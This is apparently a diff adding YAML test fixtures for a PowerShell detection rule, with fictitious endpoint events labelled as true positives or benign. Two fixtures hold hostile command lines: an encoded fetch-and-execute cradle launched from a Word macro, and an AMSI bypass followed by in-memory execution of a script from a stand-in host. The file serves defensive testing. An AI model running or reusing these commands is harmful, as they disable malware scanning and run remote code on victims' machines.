@@ -1,0 +1,91 @@
+# Casos de teste - dados FICTÍCIOS (hosts *.contoso-lab.local, domínios .test reservados - RFC 2606).
+# Strings em aspas simples YAML para preservar barras invertidas das linhas de comando.
+cases:
+  - name: tp_macro_office_encoded_download_cradle
+    type: true_positive
+    description: >-
+      Documento Word malicioso (phishing) executa PowerShell oculto com -enc contendo
+      IEX + Net.WebClient.DownloadString. Score esperado = 10 (High).
+    data:
+      DeviceProcessEvents:
+        - TimeGenerated: "-5m"
+          DeviceId: dev-0001
+          DeviceName: wks-fin-017.contoso-lab.local
+          AccountDomain: CONTOSO-LAB
+          AccountName: ana.ribeiro
+          FileName: powershell.exe
+          FolderPath: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe'
+          ProcessCommandLine: 'powershell.exe -nop -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAOgAvAC8AdQBwAGQAYQB0AGUALgBjAG8AbgB0AG8AcwBvAC0AbABhAGIALgB0AGUAcwB0AC8AcwB0AGEAZwBlADIALgBwAHMAMQAnACkA'
+          InitiatingProcessFileName: WINWORD.EXE
+          InitiatingProcessCommandLine: '"WINWORD.EXE" /n "C:\Users\ana.ribeiro\Downloads\Fatura_Dezembro.docm"'
+          SHA256: "0000000000000000000000000000000000000000000000000000000000000001"
+          ReportId: 1001
+    expect:
+      row_count: 1
+      rows_contain:
+        - DeviceName: wks-fin-017.contoso-lab.local
+          RiskScore: 10
+          AlertSeverity: High
+          DecodedCommand: {contains: DownloadString}
+
+  - name: tp_amsi_bypass_inline
+    type: true_positive
+    description: Tentativa de desabilitar o AMSI seguida de download e execução em memória.
+    data:
+      DeviceProcessEvents:
+        - TimeGenerated: "-2m"
+          DeviceId: dev-0002
+          DeviceName: wks-rh-003.contoso-lab.local
+          AccountDomain: CONTOSO-LAB
+          AccountName: joao.pereira
+          FileName: pwsh.exe
+          ProcessCommandLine: 'pwsh.exe -c "[Ref].Assembly.GetType(''System.Management.Automation.AmsiUtils'').GetField(''amsiInitFailed'',''NonPublic,Static'').SetValue($null,$true); iex (iwr http://cdn.contoso-lab.test/p.ps1 -UseBasicParsing)"'
+          InitiatingProcessFileName: explorer.exe
+          ReportId: 1002
+    expect:
+      row_count: 1
+      rows_contain:
+        - DeviceName: wks-rh-003.contoso-lab.local
+          AlertSeverity: High
+
+  - name: fp_sccm_encoded_inventory
+    type: benign
+    description: SCCM (CcmExec.exe) roda inventário com -EncodedCommand. Pai na allowlist - não alerta.
+    data:
+      DeviceProcessEvents:
+        - TimeGenerated: "-10m"
+          DeviceName: srv-app-01.contoso-lab.local
+          AccountName: system
+          FileName: powershell.exe
+          ProcessCommandLine: 'powershell.exe -NoProfile -ExecutionPolicy Bypass -EncodedCommand RwBlAHQALQBDAGkAbQBJAG4AcwB0AGEAbgBjAGUAIAAtAEMAbABhAHMAcwBOAGEAbQBlACAAVwBpAG4AMwAyAF8AQwBvAG0AcAB1AHQAZQByAFMAeQBzAHQAZQBtACAAfAAgAE8AdQB0AC0ARgBpAGwAZQAgAEMAOgBcAFcAaQBuAGQAbwB3AHMAXABDAEMATQBcAEwAbwBnAHMAXABpAG4AdgAuAHQAeAB0AA=='
+          InitiatingProcessFileName: CcmExec.exe
+    expect:
+      row_count: 0
+
+  - name: fp_script_admin_agendado
+    type: benign
+    description: Tarefa agendada de backup com -NoProfile -ExecutionPolicy Bypass -File (score 2).
+    data:
+      DeviceProcessEvents:
+        - TimeGenerated: "-20m"
+          DeviceName: srv-sql-02.contoso-lab.local
+          AccountName: svc-backup
+          FileName: powershell.exe
+          ProcessCommandLine: 'powershell.exe -NoProfile -ExecutionPolicy Bypass -File C:\Scripts\Backup-SQL.ps1'
+          InitiatingProcessFileName: svchost.exe
+    expect:
+      row_count: 0
+
+  - name: fp_instalador_baixando_pacote
+    type: benign
+    description: Técnico baixa um instalador com Invoke-WebRequest (download sem execução em memória, score 2).
+    data:
+      DeviceProcessEvents:
+        - TimeGenerated: "-30m"
+          DeviceName: wks-ti-001.contoso-lab.local
+          AccountName: carlos.ti
+          FileName: powershell.exe
+          ProcessCommandLine: 'powershell.exe -Command "Invoke-WebRequest -Uri https://download.contoso-lab.test/agent.msi -OutFile C:\Temp\agent.msi"'
+          InitiatingProcessFileName: explorer.exe
+    expect:
+      row_count: 0
